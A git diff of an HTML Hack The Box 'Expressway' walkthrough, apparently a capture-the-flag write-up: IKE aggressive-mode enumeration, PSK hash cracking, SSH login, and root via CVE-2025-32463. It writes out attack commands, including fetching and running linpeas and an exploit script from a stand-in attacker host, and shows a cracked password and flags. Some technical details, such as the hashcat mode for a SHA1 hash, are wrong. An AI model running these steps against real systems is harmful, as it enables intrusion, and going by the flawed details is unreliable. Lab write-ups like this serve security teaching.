@@ -1,130 +1,107 @@
 <!DOCTYPE html>
+
 <html lang="en">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>HTB Expressway Walkthrough</title>
-  <link rel="stylesheet" href="../assets/style.css" />
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <meta name="description" content="Complete walkthrough of the HackTheBox Expressway machine featuring IKE/IPSec enumeration, PSK cracking, SSH authentication, and CVE-2025-32463 sudo privilege escalation.">
-  <meta name="keywords" content="expressway, hackthebox, IKE, IPSec, VPN, PSK cracking, ike-scan, CVE-2025-32463, sudo chroot, privilege escalation">
-  <meta name="author" content="Justin Van Den Hurk">
-</head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>HTB Expressway Walkthrough | Justin Van Den Hurk</title>
+<link href="../assets/style.css" rel="stylesheet"/>
+<link href="https://fonts.googleapis.com" rel="preconnect"/>
+<link crossorigin="" href="https://fonts.gstatic.com" rel="preconnect"/>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;display=swap" rel="stylesheet"/>
+<meta content="Complete walkthrough of the HackTheBox Expressway machine featuring IKE/IPSec enumeration, PSK cracking, SSH authentication, and CVE-2025-32463 sudo privilege escalation." name="description"/>
+<meta content="expressway, hackthebox, IKE, IPSec, VPN, PSK cracking, ike-scan, CVE-2025-32463, sudo chroot, privilege escalation" name="keywords"/>
+<meta content="Justin Van Den Hurk" name="author"/>
+<meta content="light" name="color-scheme"/><link href="https://writeup.justinvandenhurk.au/writeups/expressway.html" rel="canonical"/><meta content="HTB Expressway Walkthrough" property="og:title"/><meta content="article" property="og:type"/><meta content="https://writeup.justinvandenhurk.au/writeups/expressway.html" property="og:url"/><meta content="Complete walkthrough of the HackTheBox Expressway machine featuring IKE/IPSec enumeration, PSK cracking, SSH authentication, and CVE-2025-32463 sudo privilege escalation." property="og:description"/></head>
 <body>
-  <div class="container">
-    <header>
-      <a href="../" class="back-link">Back to Writeups</a>
-      
-      <h1>HTB Expressway Walkthrough</h1>
-      <p class="subtitle">IKE/IPSec Exploitation & Sudo Chroot Privilege Escalation</p>
-      
-      <div class="challenge-info">
-        <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
-          <span class="text-muted">Published: October 3, 2025</span>
-          <span class="text-muted">Difficulty: Medium</span>
-        </div>
-        <p>Expressway is a HackTheBox machine that demonstrates VPN security vulnerabilities through IKE/IPSec aggressive mode exploitation and Pre-Shared Key (PSK) cracking. This machine teaches network protocol analysis, VPN security assessment, and exploiting CVE-2025-32463 in sudo for privilege escalation.</p>
-      </div>
-    </header>
-
-    <nav id="pre-security-nav">
-      <ul class="section-nav">
-        <li><a href="#reconnaissance">Reconnaissance</a></li>
-        <li><a href="#ike-enumeration">IKE Enumeration</a></li>
-        <li><a href="#psk-cracking">PSK Cracking</a></li>
-        <li><a href="#privilege-escalation">Privilege Escalation</a></li>
-      </ul>
-    </nav>
-
-    <main>
-      <article>
-        <section id="reconnaissance">
-          <h2>Reconnaissance Phase</h2>
-          
-          <div class="level-solution">
-            <h3>TCP Port Scanning</h3>
-            <p><strong>Objective:</strong> Discover open TCP ports and identify SSH authentication methods.</p>
-            
-            <p>Perform a targeted scan on SSH with authentication method enumeration:</p>
-            <pre><code>sudo nmap -p22 -sV --script ssh-auth-methods &lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Results:</p>
-            <pre><code>PORT   STATE SERVICE VERSION
+<div class="container container-wide" id="top">
+<header>
+<a class="back-link" href="../">Back to Writeups</a>
+<span class="article-category">CTF Walkthrough · Hack The Box</span><h1>HTB Expressway Walkthrough</h1>
+<p class="subtitle">IKE/IPSec Exploitation &amp; Sudo Chroot Privilege Escalation</p>
+<div class="challenge-info">
+<div class="article-meta">
+<span class="text-muted">Published: <time datetime="2025-10-03">October 3, 2025</time></span>
+<span class="text-muted">Difficulty: Medium</span>
+</div>
+<p>Expressway is a HackTheBox machine that demonstrates VPN security vulnerabilities through IKE/IPSec aggressive mode exploitation and Pre-Shared Key (PSK) cracking. This machine teaches network protocol analysis, VPN security assessment, and exploiting CVE-2025-32463 in sudo for privilege escalation.</p>
+</div>
+</header>
+<div class="article-layout"><nav aria-label="On this page" class="table-of-contents" id="article-toc"><span aria-hidden="true" id="pre-security-nav"></span><h2>On this page</h2>
+<ul>
+<li><a href="#reconnaissance">Reconnaissance</a></li>
+<li><a href="#ike-enumeration">IKE Enumeration</a></li>
+<li><a href="#psk-cracking">PSK Cracking</a></li>
+<li><a href="#privilege-escalation">Privilege Escalation</a></li>
+<li><a href="#summary">Challenge Summary</a></li></ul>
+</nav><main class="article-content" id="main-content">
+<article>
+<section id="reconnaissance">
+<h2>Reconnaissance Phase</h2>
+<div class="level-solution">
+<h3>TCP Port Scanning</h3>
+<p><strong>Objective:</strong> Discover open TCP ports and identify SSH authentication methods.</p>
+<p>Perform a targeted scan on SSH with authentication method enumeration:</p>
+<pre><code>sudo nmap -p22 -sV --script ssh-auth-methods &lt;TARGET_IP&gt;</code></pre>
+<p>Results:</p>
+<pre><code>PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 10.0p2 Debian 8 (protocol 2.0)
 | ssh-auth-methods: 
 |   Supported authentication methods: 
 |     publickey
 |_    password
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
-            
-            <p><strong>Key Findings:</strong></p>
-            <ul>
-              <li>SSH service running OpenSSH 10.0p2</li>
-              <li>Both publickey and password authentication enabled</li>
-              <li>Debian 8 Linux system</li>
-            </ul>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>SSH authentication method enumeration helps identify available attack vectors. Both password and key-based authentication being enabled provides multiple potential entry points.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>UDP Port Scanning</h3>
-            <p><strong>Objective:</strong> Discover UDP services, particularly VPN-related protocols.</p>
-            
-            <p>Scan the top 15 UDP ports:</p>
-            <pre><code>sudo nmap -sU -sV --top-ports 15 &lt;TARGET_IP&gt; -v</code></pre>
-            
-            <p><strong>Discovery:</strong></p>
-            <pre><code>Discovered open port 500/udp on &lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Port 500/UDP is used by IKE (Internet Key Exchange), which is the foundation of IPSec VPN connections.</p>
-            
-            <p><strong>IKE Version Detection:</strong></p>
-            <pre><code>sudo nmap -sU -p 500 --script ike-version &lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Results:</p>
-            <pre><code>PORT    STATE SERVICE
+<p><strong>Key Findings:</strong></p>
+<ul>
+<li>SSH service running OpenSSH 10.0p2</li>
+<li>Both publickey and password authentication enabled</li>
+<li>Debian 8 Linux system</li>
+</ul>
+<p><strong>Key Learnings:</strong></p>
+<p>SSH authentication method enumeration helps identify available attack vectors. Both password and key-based authentication being enabled provides multiple potential entry points.</p>
+</div>
+<div class="level-solution">
+<h3>UDP Port Scanning</h3>
+<p><strong>Objective:</strong> Discover UDP services, particularly VPN-related protocols.</p>
+<p>Scan the top 15 UDP ports:</p>
+<pre><code>sudo nmap -sU -sV --top-ports 15 &lt;TARGET_IP&gt; -v</code></pre>
+<p><strong>Discovery:</strong></p>
+<pre><code>Discovered open port 500/udp on &lt;TARGET_IP&gt;</code></pre>
+<p>Port 500/UDP is used by IKE (Internet Key Exchange), which is the foundation of IPSec VPN connections.</p>
+<p><strong>IKE Version Detection:</strong></p>
+<pre><code>sudo nmap -sU -p 500 --script ike-version &lt;TARGET_IP&gt;</code></pre>
+<p>Results:</p>
+<pre><code>PORT    STATE SERVICE
 500/udp open  isakmp
 | ike-version: 
 |   attributes: 
 |     XAUTH
 |_    Dead Peer Detection v1.0</code></pre>
-            
-            <p><strong>Key Findings:</strong></p>
-            <ul>
-              <li>IKE/ISAKMP service on UDP port 500</li>
-              <li>XAUTH (Extended Authentication) supported</li>
-              <li>Dead Peer Detection v1.0 enabled</li>
-            </ul>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>UDP scanning is essential for discovering VPN and tunneling services. Port 500 is standard for IKE, which negotiates IPSec VPN connections.</p>
-          </div>
-        </section>
-
-        <section id="ike-enumeration">
-          <h2>IKE/IPSec Enumeration</h2>
-          
-          <div class="level-solution">
-            <h3>IKE Aggressive Mode Scanning</h3>
-            <p><strong>Objective:</strong> Enumerate IKE aggressive mode to extract PSK hash for cracking.</p>
-            
-            <p><strong>Understanding IKE Modes:</strong></p>
-            <ul>
-              <li><strong>Main Mode:</strong> More secure but slower (6 messages)</li>
-              <li><strong>Aggressive Mode:</strong> Faster but exposes PSK hash (3 messages)</li>
-            </ul>
-            
-            <p>Aggressive mode is vulnerable because it sends the PSK hash in plaintext, allowing offline brute force attacks.</p>
-            
-            <p><strong>Initial Aggressive Mode Scan:</strong></p>
-            <pre><code>sudo ike-scan -A -M &lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Results:</p>
-            <pre><code>10.10.11.87     Aggressive Mode Handshake returned
+<p><strong>Key Findings:</strong></p>
+<ul>
+<li>IKE/ISAKMP service on UDP port 500</li>
+<li>XAUTH (Extended Authentication) supported</li>
+<li>Dead Peer Detection v1.0 enabled</li>
+</ul>
+<p><strong>Key Learnings:</strong></p>
+<p>UDP scanning is essential for discovering VPN and tunneling services. Port 500 is standard for IKE, which negotiates IPSec VPN connections.</p>
+</div>
+</section>
+<section id="ike-enumeration">
+<h2>IKE/IPSec Enumeration</h2>
+<div class="level-solution">
+<h3>IKE Aggressive Mode Scanning</h3>
+<p><strong>Objective:</strong> Enumerate IKE aggressive mode to extract PSK hash for cracking.</p>
+<p><strong>Understanding IKE Modes:</strong></p>
+<ul>
+<li><strong>Main Mode:</strong> More secure but slower (6 messages)</li>
+<li><strong>Aggressive Mode:</strong> Faster but exposes PSK hash (3 messages)</li>
+</ul>
+<p>Aggressive mode is vulnerable because it sends the PSK hash in plaintext, allowing offline brute force attacks.</p>
+<p><strong>Initial Aggressive Mode Scan:</strong></p>
+<pre><code>sudo ike-scan -A -M &lt;TARGET_IP&gt;</code></pre>
+<p>Results:</p>
+<pre><code>10.10.11.87     Aggressive Mode Handshake returned
         HDR=(CKY-R=531bd2eace1c7d31)
         SA=(Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800)
         KeyExchange(128 bytes)
@@ -133,42 +110,35 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
         VID=09002689dfd6b712 (XAUTH)
         VID=afcad71368a1f1c96b8696fc77570100 (Dead Peer Detection v1.0)
         Hash(20 bytes)</code></pre>
-            
-            <p><strong>Critical Discovery:</strong></p>
-            <div class="flag-container">
-              <strong>VPN User ID: ike@expressway.htb</strong>
-            </div>
-            
-            <p><strong>Encryption Details:</strong></p>
-            <ul>
-              <li><strong>Encryption:</strong> 3DES</li>
-              <li><strong>Hash:</strong> SHA1</li>
-              <li><strong>DH Group:</strong> Group 2 (modp1024)</li>
-              <li><strong>Authentication:</strong> PSK (Pre-Shared Key)</li>
-              <li><strong>Lifetime:</strong> 28800 seconds (8 hours)</li>
-            </ul>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>IKE aggressive mode leaks sensitive information including user identities and allows PSK hash extraction. This is a significant security vulnerability in VPN configurations.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>PSK Hash Extraction</h3>
-            <p><strong>Objective:</strong> Extract the PSK hash in a format suitable for offline cracking.</p>
-            
-            <p>Use the discovered user ID to extract PSK parameters:</p>
-            <pre><code>sudo ike-scan -A -M -P --id=ike@expressway.htb &lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Command explanation:</p>
-            <ul>
-              <li><code>-A</code>: Use aggressive mode</li>
-              <li><code>-M</code>: Split transform sets</li>
-              <li><code>-P</code>: Output PSK parameters for cracking</li>
-              <li><code>--id</code>: Specify the VPN user ID</li>
-            </ul>
-            
-            <p>Results:</p>
-            <pre><code>Starting ike-scan 1.9.6 with 1 hosts (http://www.nta-monitor.com/tools/ike-scan/)
+<p><strong>Critical Discovery:</strong></p>
+<div class="flag-container">
+<strong>VPN User ID: ike@expressway.htb</strong>
+</div>
+<p><strong>Encryption Details:</strong></p>
+<ul>
+<li><strong>Encryption:</strong> 3DES</li>
+<li><strong>Hash:</strong> SHA1</li>
+<li><strong>DH Group:</strong> Group 2 (modp1024)</li>
+<li><strong>Authentication:</strong> PSK (Pre-Shared Key)</li>
+<li><strong>Lifetime:</strong> 28800 seconds (8 hours)</li>
+</ul>
+<p><strong>Key Learnings:</strong></p>
+<p>IKE aggressive mode leaks sensitive information including user identities and allows PSK hash extraction. This is a significant security vulnerability in VPN configurations.</p>
+</div>
+<div class="level-solution">
+<h3>PSK Hash Extraction</h3>
+<p><strong>Objective:</strong> Extract the PSK hash in a format suitable for offline cracking.</p>
+<p>Use the discovered user ID to extract PSK parameters:</p>
+<pre><code>sudo ike-scan -A -M -P --id=ike@expressway.htb &lt;TARGET_IP&gt;</code></pre>
+<p>Command explanation:</p>
+<ul>
+<li><code>-A</code>: Use aggressive mode</li>
+<li><code>-M</code>: Split transform sets</li>
+<li><code>-P</code>: Output PSK parameters for cracking</li>
+<li><code>--id</code>: Specify the VPN user ID</li>
+</ul>
+<p>Results:</p>
+<pre><code>Starting ike-scan 1.9.6 with 1 hosts (http://www.nta-monitor.com/tools/ike-scan/)
 10.10.11.87     Aggressive Mode Handshake returned
         HDR=(CKY-R=13bad56708b6f725)
         SA=(Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800)
@@ -181,73 +151,57 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
 
 IKE PSK parameters (g_xr:g_xi:cky_r:cky_i:sai_b:idir_b:ni_b:nr_b:hash_r):
 8c3d18d9b709f348d25b286d6563acc98a65cd386722773a27eccc418ec0c7d3318617398a8f04ad92fb48fcb9490bc2ea03dfa3aaecc378c3ac8e99da12eb54e63f36b922362a993b4f6487355bfd61000b3f2b842ecdc799e57aa2b362a2f4e5e023c0d20ad33f3007cb1dd6cfa35b2d3a8afa12c6f5b5154a3a9a38c60857:cee9578143b99a88fef49e086e73ef9e35317abedcc664f9bc26842b33ea70af4c6dd92a56037787a6ee49bc1a7517d2da46061679bbac717a5e4ab0e408229782b0d5c19f47bea2fd9d1d5c88bb80eb96ecf0c7c58de4d3afed05e9dbbb8b423b3013479e1508ee1681abff2b4e9e3a46a623b09ebc1f9f5e92ecf24e8aa3c2:13bad56708b6f725:0a5b5e672081dacf:00000001000000010000009801010004030000240101000080010005800200028003000180040002800b0001000c000400007080030000240201000080010005800200018003000180040002800b0001000c000400007080030000240301000080010001800200028003000180040002800b0001000c000400007080000000240401000080010001800200018003000180040002800b0001000c000400007080:03000000696b6540657870726573737761792e687462:048481af1437ae18b3a9a07893185480e1354afd:25ed6e5c8609307d34d1b72e98ec655e188d85be1183f4e113c3164e49adc516:443628570f8d2410f7fb0325b34a44f3f4ac2117</code></pre>
-            
-            <p><strong>Save PSK Hash:</strong></p>
-            <p>Create a file to store the PSK parameters:</p>
-            <pre><code>sudo nano psk-hash.txt</code></pre>
-            
-            <p>Paste the entire PSK parameter string (the long colon-separated hash from the output).</p>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>The PSK parameters contain all necessary cryptographic material to perform offline dictionary attacks against the Pre-Shared Key. This data includes Diffie-Hellman exchanges, cookies, nonces, and the hash to crack.</p>
-          </div>
-        </section>
-
-        <section id="psk-cracking">
-          <h2>Pre-Shared Key Cracking</h2>
-          
-          <div class="level-solution">
-            <h3>Dictionary Attack on PSK</h3>
-            <p><strong>Objective:</strong> Crack the Pre-Shared Key using dictionary attacks.</p>
-            
-            <p>Use psk-crack (part of ike-scan package) to crack the PSK:</p>
-            <pre><code>psk-crack -d /usr/share/wordlists/rockyou.txt psk-hash.txt</code></pre>
-            
-            <p>Command explanation:</p>
-            <ul>
-              <li><code>-d</code>: Dictionary file to use (rockyou.txt)</li>
-              <li><code>psk-hash.txt</code>: File containing PSK parameters</li>
-            </ul>
-            
-            <p>Cracking output:</p>
-            <pre><code>Starting psk-crack [ike-scan 1.9.6] (http://www.nta-monitor.com/tools/ike-scan/)
+<p><strong>Save PSK Hash:</strong></p>
+<p>Create a file to store the PSK parameters:</p>
+<pre><code>sudo nano psk-hash.txt</code></pre>
+<p>Paste the entire PSK parameter string (the long colon-separated hash from the output).</p>
+<p><strong>Key Learnings:</strong></p>
+<p>The PSK parameters contain all necessary cryptographic material to perform offline dictionary attacks against the Pre-Shared Key. This data includes Diffie-Hellman exchanges, cookies, nonces, and the hash to crack.</p>
+</div>
+</section>
+<section id="psk-cracking">
+<h2>Pre-Shared Key Cracking</h2>
+<div class="level-solution">
+<h3>Dictionary Attack on PSK</h3>
+<p><strong>Objective:</strong> Crack the Pre-Shared Key using dictionary attacks.</p>
+<p>Use psk-crack (part of ike-scan package) to crack the PSK:</p>
+<pre><code>psk-crack -d /usr/share/wordlists/rockyou.txt psk-hash.txt</code></pre>
+<p>Command explanation:</p>
+<ul>
+<li><code>-d</code>: Dictionary file to use (rockyou.txt)</li>
+<li><code>psk-hash.txt</code>: File containing PSK parameters</li>
+</ul>
+<p>Cracking output:</p>
+<pre><code>Starting psk-crack [ike-scan 1.9.6] (http://www.nta-monitor.com/tools/ike-scan/)
 Running in dictionary cracking mode
 key "freakingrockstarontheroad" matches SHA1 hash 0bcb9a8e9c95bb108ca3b0dd3866c9c9156fd6ea
 Ending psk-crack: 8045040 iterations in 5.276 seconds (1524824.57 iterations/sec)</code></pre>
-            
-            <div class="flag-container">
-              <strong>Cracked PSK: freakingrockstarontheroad</strong>
-            </div>
-            
-            <p><strong>Alternative Cracking Tools:</strong></p>
-            <pre><code># Using hashcat (mode 5300 for IKE PSK MD5)
+<div class="flag-container">
+<strong>Cracked PSK: freakingrockstarontheroad</strong>
+</div>
+<p><strong>Alternative Cracking Tools:</strong></p>
+<pre><code># Using hashcat (mode 5300 for IKE PSK MD5)
 hashcat -m 5300 -a 0 psk-hash.txt /usr/share/wordlists/rockyou.txt
 
 # Using John the Ripper
 # Convert to john format first
 john --wordlist=/usr/share/wordlists/rockyou.txt psk-hash.txt</code></pre>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>Weak Pre-Shared Keys in VPN configurations are vulnerable to dictionary attacks. Organizations should use strong, random PSKs and avoid aggressive mode when possible.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>SSH Access with Cracked Credentials</h3>
-            <p><strong>Objective:</strong> Use the discovered username and cracked password for SSH authentication.</p>
-            
-            <p>Compile discovered credentials:</p>
-            <div class="flag-container">
-              <strong>Username: ike</strong> (from ike@expressway.htb)<br>
-              <strong>Password: freakingrockstarontheroad</strong>
-            </div>
-            
-            <p>Connect via SSH:</p>
-            <pre><code>ssh ike@&lt;TARGET_IP&gt;</code></pre>
-            
-            <p>Enter password when prompted: <code>freakingrockstarontheroad</code></p>
-            
-            <p><strong>Initial Enumeration:</strong></p>
-            <pre><code># Check current user and privileges
+<p><strong>Key Learnings:</strong></p>
+<p>Weak Pre-Shared Keys in VPN configurations are vulnerable to dictionary attacks. Organizations should use strong, random PSKs and avoid aggressive mode when possible.</p>
+</div>
+<div class="level-solution">
+<h3>SSH Access with Cracked Credentials</h3>
+<p><strong>Objective:</strong> Use the discovered username and cracked password for SSH authentication.</p>
+<p>Compile discovered credentials:</p>
+<div class="flag-container">
+<strong>Username: ike</strong> (from ike@expressway.htb)<br/>
+<strong>Password: freakingrockstarontheroad</strong>
+</div>
+<p>Connect via SSH:</p>
+<pre><code>ssh ike@&lt;TARGET_IP&gt;</code></pre>
+<p>Enter password when prompted: <code>freakingrockstarontheroad</code></p>
+<p><strong>Initial Enumeration:</strong></p>
+<pre><code># Check current user and privileges
 whoami
 id
 
@@ -256,34 +210,27 @@ ls -la
 
 # Check for user flag
 cat user.txt</code></pre>
-            
-            <div class="flag-container">
-              <strong>🚩 User Flag: 72ca3e6bb548d8f5b4b473a9a1a3790c</strong>
-            </div>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>VPN credentials often match system login credentials. Organizations frequently reuse PSKs as system passwords, creating multiple attack vectors from a single compromised secret.</p>
-          </div>
-        </section>
-
-        <section id="privilege-escalation">
-          <h2>Privilege Escalation to Root</h2>
-          
-          <div class="level-solution">
-            <h3>System Enumeration with LinPEAS</h3>
-            <p><strong>Objective:</strong> Perform automated privilege escalation enumeration.</p>
-            
-            <p>Upload and run LinPEAS for comprehensive system enumeration:</p>
-            
-            <p><strong>Download LinPEAS:</strong></p>
-            <pre><code># On your attacking machine
+<div class="flag-container">
+<strong>🚩 User Flag: 72ca3e6bb548d8f5b4b473a9a1a3790c</strong>
+</div>
+<p><strong>Key Learnings:</strong></p>
+<p>VPN credentials often match system login credentials. Organizations frequently reuse PSKs as system passwords, creating multiple attack vectors from a single compromised secret.</p>
+</div>
+</section>
+<section id="privilege-escalation">
+<h2>Privilege Escalation to Root</h2>
+<div class="level-solution">
+<h3>System Enumeration with LinPEAS</h3>
+<p><strong>Objective:</strong> Perform automated privilege escalation enumeration.</p>
+<p>Upload and run LinPEAS for comprehensive system enumeration:</p>
+<p><strong>Download LinPEAS:</strong></p>
+<pre><code># On your attacking machine
 wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
 
 # Start a web server
 python3 -m http.server 8000</code></pre>
-            
-            <p><strong>On Target Machine:</strong></p>
-            <pre><code># Download LinPEAS
+<p><strong>On Target Machine:</strong></p>
+<pre><code># Download LinPEAS
 wget http://YOUR_IP:8000/linpeas.sh
 
 # Make executable
@@ -291,97 +238,76 @@ chmod +x linpeas.sh
 
 # Run LinPEAS
 ./linpeas.sh</code></pre>
-            
-            <p>LinPEAS identifies potential privilege escalation vectors including vulnerable sudo versions.</p>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>Automated enumeration tools like LinPEAS save time and often identify vulnerabilities that manual checks might miss. They should be part of every privilege escalation workflow.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>CVE-2025-32463: Sudo Chroot Vulnerability</h3>
-            <p><strong>Objective:</strong> Exploit the sudo chroot vulnerability to achieve root access.</p>
-            
-            <p><strong>Vulnerability Details:</strong></p>
-            <ul>
-              <li><strong>CVE:</strong> CVE-2025-32463</li>
-              <li><strong>Affected Component:</strong> sudo chroot functionality</li>
-              <li><strong>Affected Versions:</strong> sudo 1.9.17 and earlier</li>
-              <li><strong>Impact:</strong> Local privilege escalation to root</li>
-            </ul>
-            
-            <p><strong>References:</strong></p>
-            <ul>
-              <li><a href="https://medium.com/@huzi093/linux-privilege-escalation-for-beginners-part-9-escalation-via-cve-2025-32463-sudo-chroot-1-9-17-410d8904f910" target="_blank" rel="noopener noreferrer">Medium Article: CVE-2025-32463 Exploitation</a></li>
-              <li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot" target="_blank" rel="noopener noreferrer">GitHub: CVE-2025-32463 Exploit (chwoot)</a></li>
-            </ul>
-            
-            <p><strong>Vulnerability Explanation:</strong></p>
-            <p>The vulnerability exists in how sudo handles chroot environments. When certain conditions are met, an attacker can escape the chroot jail and execute commands with elevated privileges, leading to full root access.</p>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>Sudo vulnerabilities are particularly dangerous because sudo is installed on nearly every Linux system and is frequently used for privilege elevation. Keeping sudo updated is critical for system security.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>Exploit Deployment and Execution</h3>
-            <p><strong>Objective:</strong> Deploy and execute the CVE-2025-32463 exploit.</p>
-            
-            <p><strong>Step 1: Download Exploit</strong></p>
-            <pre><code># On attacking machine
+<p>LinPEAS identifies potential privilege escalation vectors including vulnerable sudo versions.</p>
+<p><strong>Key Learnings:</strong></p>
+<p>Automated enumeration tools like LinPEAS save time and often identify vulnerabilities that manual checks might miss. They should be part of every privilege escalation workflow.</p>
+</div>
+<div class="level-solution">
+<h3>CVE-2025-32463: Sudo Chroot Vulnerability</h3>
+<p><strong>Objective:</strong> Exploit the sudo chroot vulnerability to achieve root access.</p>
+<p><strong>Vulnerability Details:</strong></p>
+<ul>
+<li><strong>CVE:</strong> CVE-2025-32463</li>
+<li><strong>Affected Component:</strong> sudo chroot functionality</li>
+<li><strong>Affected Versions:</strong> sudo 1.9.17 and earlier</li>
+<li><strong>Impact:</strong> Local privilege escalation to root</li>
+</ul>
+<p><strong>References:</strong></p>
+<ul>
+<li><a href="https://medium.com/@huzi093/linux-privilege-escalation-for-beginners-part-9-escalation-via-cve-2025-32463-sudo-chroot-1-9-17-410d8904f910" rel="noopener noreferrer" target="_blank">Medium Article: CVE-2025-32463 Exploitation</a></li>
+<li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot" rel="noopener noreferrer" target="_blank">GitHub: CVE-2025-32463 Exploit (chwoot)</a></li>
+</ul>
+<p><strong>Vulnerability Explanation:</strong></p>
+<p>The vulnerability exists in how sudo handles chroot environments. When certain conditions are met, an attacker can escape the chroot jail and execute commands with elevated privileges, leading to full root access.</p>
+<p><strong>Key Learnings:</strong></p>
+<p>Sudo vulnerabilities are particularly dangerous because sudo is installed on nearly every Linux system and is frequently used for privilege elevation. Keeping sudo updated is critical for system security.</p>
+</div>
+<div class="level-solution">
+<h3>Exploit Deployment and Execution</h3>
+<p><strong>Objective:</strong> Deploy and execute the CVE-2025-32463 exploit.</p>
+<p><strong>Step 1: Download Exploit</strong></p>
+<pre><code># On attacking machine
 git clone https://github.com/pr0v3rbs/CVE-2025-32463_chwoot
 cd CVE-2025-32463_chwoot
 
 # Start web server
 python3 -m http.server 8000</code></pre>
-            
-            <p><strong>Step 2: Transfer to Target</strong></p>
-            <pre><code># On target machine
+<p><strong>Step 2: Transfer to Target</strong></p>
+<pre><code># On target machine
 cd /tmp
 wget http://YOUR_IP:8000/exploit.sh
 
 # Or if you copied the code directly
 nano exploit.sh
 # Paste the exploit code</code></pre>
-            
-            <p><strong>Step 3: Make Executable</strong></p>
-            <pre><code>chmod 766 exploit.sh</code></pre>
-            
-            <p>The <code>766</code> permissions give:</p>
-            <ul>
-              <li>Owner: read, write, execute (7)</li>
-              <li>Group: read, write (6)</li>
-              <li>Others: read, write (6)</li>
-            </ul>
-            
-            <p><strong>Step 4: Execute Exploit</strong></p>
-            <pre><code>./exploit.sh</code></pre>
-            
-            <p>The exploit should successfully escalate privileges to root.</p>
-            
-            <p><strong>Verify Root Access:</strong></p>
-            <pre><code>whoami
+<p><strong>Step 3: Make Executable</strong></p>
+<pre><code>chmod 766 exploit.sh</code></pre>
+<p>The <code>766</code> permissions give:</p>
+<ul>
+<li>Owner: read, write, execute (7)</li>
+<li>Group: read, write (6)</li>
+<li>Others: read, write (6)</li>
+</ul>
+<p><strong>Step 4: Execute Exploit</strong></p>
+<pre><code>./exploit.sh</code></pre>
+<p>The exploit should successfully escalate privileges to root.</p>
+<p><strong>Verify Root Access:</strong></p>
+<pre><code>whoami
 id</code></pre>
-            
-            <p>Output should confirm root privileges.</p>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>Public exploits are readily available for known CVEs. Organizations must patch critical vulnerabilities quickly to prevent exploitation with publicly available tools.</p>
-          </div>
-
-          <div class="level-solution">
-            <h3>Root Flag Retrieval</h3>
-            <p><strong>Objective:</strong> Retrieve the root flag and complete the challenge.</p>
-            
-            <p>Navigate to root directory and read the flag:</p>
-            <pre><code>cat /root/root.txt</code></pre>
-            
-            <div class="flag-container">
-              <strong>🚩 Root Flag: ba620c13e51a134a10db4a468393578b</strong>
-            </div>
-            
-            <p><strong>Post-Exploitation Activities:</strong></p>
-            <pre><code># View root directory contents
+<p>Output should confirm root privileges.</p>
+<p><strong>Key Learnings:</strong></p>
+<p>Public exploits are readily available for known CVEs. Organizations must patch critical vulnerabilities quickly to prevent exploitation with publicly available tools.</p>
+</div>
+<div class="level-solution">
+<h3>Root Flag Retrieval</h3>
+<p><strong>Objective:</strong> Retrieve the root flag and complete the challenge.</p>
+<p>Navigate to root directory and read the flag:</p>
+<pre><code>cat /root/root.txt</code></pre>
+<div class="flag-container">
+<strong>🚩 Root Flag: ba620c13e51a134a10db4a468393578b</strong>
+</div>
+<p><strong>Post-Exploitation Activities:</strong></p>
+<pre><code># View root directory contents
 ls -la /root/
 
 # Check sudo version
@@ -400,116 +326,104 @@ cat /root/.bash_history
 # Check cron jobs
 crontab -l
 ls -la /etc/cron*</code></pre>
-            
-            <p><strong>Key Learnings:</strong></p>
-            <p>Root access provides complete system control. In real penetration tests, this stage would involve documenting all findings, collecting evidence, and preparing the final report.</p>
-          </div>
-        </section>
+<p><strong>Key Learnings:</strong></p>
+<p>Root access provides complete system control. In real penetration tests, this stage would involve documenting all findings, collecting evidence, and preparing the final report.</p>
+</div>
+</section>
+<section id="summary">
+<h2>Challenge Summary</h2>
+<div class="level-solution">
+<h3>Complete Attack Chain</h3>
+<p><strong>Full Exploitation Path:</strong></p>
+<ol>
+<li><strong>TCP Reconnaissance:</strong> Discovered SSH service with multiple authentication methods</li>
+<li><strong>UDP Scanning:</strong> Identified IKE/IPSec service on port 500</li>
+<li><strong>IKE Enumeration:</strong> Discovered aggressive mode enabled with user identity leak</li>
+<li><strong>PSK Extraction:</strong> Captured Pre-Shared Key hash using ike-scan</li>
+<li><strong>Credential Cracking:</strong> Successfully cracked PSK using dictionary attack</li>
+<li><strong>SSH Access:</strong> Used cracked credentials to authenticate via SSH</li>
